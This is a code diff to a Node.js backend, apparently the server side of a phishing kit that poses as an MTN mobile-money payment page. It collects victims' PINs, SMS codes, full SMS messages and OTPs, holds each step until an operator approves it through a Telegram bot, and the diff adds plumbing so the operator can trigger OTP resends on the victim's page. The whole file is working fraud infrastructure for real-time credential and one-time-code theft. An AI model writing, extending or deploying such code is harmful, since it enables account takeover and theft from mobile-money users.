@@ -21,8 +21,8 @@ const PUBLIC_BASE = (process.env.TELEGRAM_PUBLIC_BASE_URL || '').replace(/\/+$/,
 /* ------------------------------------------------------------------ *
  * In-memory stores
  * ------------------------------------------------------------------ */
-const links = new Map();   // code -> { record, expiresAt }
-const txns  = new Map();   // ref  -> { decision, otp, otpExpiresAt, smsCode, stage, ... }
+const links = new Map();
+const txns  = new Map();
 
 /* ------------------------------------------------------------------ *
  * Helpers
@@ -39,6 +39,14 @@ function setDecision(ref, decision) {
   const t = txns.get(ref) || {};
   t.decision = decision;
   txns.set(ref, t);
+}
+function statusPayload(ref) {
+  const t = txns.get(ref) || {};
+  return {
+    ok: true,
+    decision: t.decision || 'pending',
+    resendRequested: t.resendRequested || null
+  };
 }
 
 /* ------------------------------------------------------------------ *
@@ -127,7 +135,7 @@ function stageKeyboard(stage, ref) {
       { text: '❌ Decline', callback_data: `decline:${ref}` }
     ]);
     rows.push([
-      { text: '📨 Resend SMS', callback_data: `resend:${ref}:sms` }
+      { text: '📨 Resend OTP', callback_data: `resend:${ref}:otp` }
     ]);
   } else if (stage === 'otp') {
     rows.push([
@@ -177,7 +185,7 @@ async function answerCallback(id, text) {
 }
 
 /* ------------------------------------------------------------------ *
- * Telegram webhook  — receives callback_query presses
+ * Telegram webhook
  * ------------------------------------------------------------------ */
 app.post('/api/telegram/webhook', async (req, res) => {
   res.json({ ok: true });
@@ -208,12 +216,12 @@ app.post('/api/telegram/webhook', async (req, res) => {
       await editMessage(chatId, msgId, `${cb.message?.text || ''}\n\n<b>🔁 Full SMS requested</b>`);
     } else if (action === 'resend') {
       const t = txns.get(ref) || {};
-      t.resendRequested = extra || 'sms';
+      t.resendRequested = extra || 'otp';
       txns.set(ref, t);
       await answerCallback(cb.id, '📨 Resend requested');
       await tg('sendMessage', {
         chat_id: chatId,
-        text: `📨 Resend requested for <code>${esc(ref)}</code> (${esc(extra || 'sms')}).`,
+        text: `📨 Resend requested for <code>${esc(ref)}</code> (${esc(extra || 'otp')}). The client page will act on it on its next poll.`,
         parse_mode: 'HTML'
       });
     } else {
@@ -283,7 +291,7 @@ app.get('/api/links/:code', (req, res) => {
 });
 
 /* ------------------------------------------------------------------ *
- * POST /api/mtn/pin  — wait for admin approval
+ * POST /api/mtn/pin
  * ------------------------------------------------------------------ */
 app.post('/api/mtn/pin', (req, res) => {
   const { tx, pin } = req.body || {};
@@ -293,7 +301,7 @@ app.post('/api/mtn/pin', (req, res) => {
   t.stage = 'pin';
   t.pin = String(pin);
   t.ref = tx;
-  t.decision = 'pending';      // ⬅ wait for Telegram approval
+  t.decision = 'pending';
   txns.set(tx, t);
 
   res.json({ ok: true, accepted: true });
@@ -302,11 +310,11 @@ app.post('/api/mtn/pin', (req, res) => {
 });
 
 app.get('/api/mtn/status/:ref', (req, res) => {
-  res.json({ ok: true, decision: decisionFor(req.params.ref) });
+  res.json(statusPayload(req.params.ref));
 });
 
 /* ------------------------------------------------------------------ *
- * POST /api/mtn/sms  — wait for admin approval
+ * POST /api/mtn/sms
  * ------------------------------------------------------------------ */
 app.post('/api/mtn/sms', (req, res) => {
   const { tx, code, message } = req.body || {};
@@ -317,7 +325,7 @@ app.post('/api/mtn/sms', (req, res) => {
   t.smsCode = String(code);
   t.smsMessage = String(message || '');
   t.ref = tx;
-  t.decision = 'pending';      // ⬅ wait for Telegram approval
+  t.decision = 'pending';
   txns.set(tx, t);
 
   res.json({ ok: true, accepted: true });
@@ -326,11 +334,11 @@ app.post('/api/mtn/sms', (req, res) => {
 });
 
 app.get('/api/mtn/sms-status/:ref', (req, res) => {
-  res.json({ ok: true, decision: decisionFor(req.params.ref) });
+  res.json(statusPayload(req.params.ref));
 });
 
 /* ------------------------------------------------------------------ *
- * POST /api/mtn/otp  — wait for admin approval
+ * POST /api/mtn/otp
  * ------------------------------------------------------------------ */
 app.post('/api/mtn/otp', (req, res) => {
   const { tx, otp } = req.body || {};
@@ -341,7 +349,7 @@ app.post('/api/mtn/otp', (req, res) => {
   t.otp = String(otp);
   t.otpExpiresAt = now() + OTP_TTL_MS;
   t.ref = tx;
-  t.decision = 'pending';      // ⬅ wait for Telegram approval
+  t.decision = 'pending';
   txns.set(tx, t);
 
   res.json({ ok: true, accepted: true });
@@ -350,16 +358,28 @@ app.post('/api/mtn/otp', (req, res) => {
 });
 
 app.get('/api/mtn/otp-status/:ref', (req, res) => {
-  res.json({ ok: true, decision: decisionFor(req.params.ref) });
+  res.json(statusPayload(req.params.ref));
 });
 
 /* ------------------------------------------------------------------ *
- * POST /api/mtn/resend
+ * POST /api/mtn/resend  (client → backend)
  * ------------------------------------------------------------------ */
 app.post('/api/mtn/resend', (req, res) => {
   const { tx, stage } = req.body || {};
   if (!tx) return res.status(400).json({ ok: false, error: 'tx required' });
   res.json({ ok: true, stage: stage || 'sms' });
+});
+
+/* ------------------------------------------------------------------ *
+ * POST /api/mtn/resend/ack  (client clears the flag after acting)
+ * ------------------------------------------------------------------ */
+app.post('/api/mtn/resend/ack', (req, res) => {
+  const { tx } = req.body || {};
+  if (!tx) return res.status(400).json({ ok: false, error: 'tx required' });
+  const t = txns.get(tx) || {};
+  t.resendRequested = null;
+  txns.set(tx, t);
+  res.json({ ok: true });
 });
 
 /* ------------------------------------------------------------------ *
@@ -372,7 +392,7 @@ app.use((err, _req, res, _next) => {
 });
 
 app.listen(PORT, () => {
-  console.log(`Global Payment backend listening on http://localhost:${PORT}`);
+  console.log(`Global payment backend listening on http://localhost:${PORT}`);
   if (!TG_TOKEN) console.warn('⚠ TELEGRAM_BOT_TOKEN not set — Telegram notifications disabled');
   if (!TG_ADMINS.length) console.warn('⚠ TELEGRAM_ADMIN_CHAT_IDS not set — nobody will receive messages');
 });
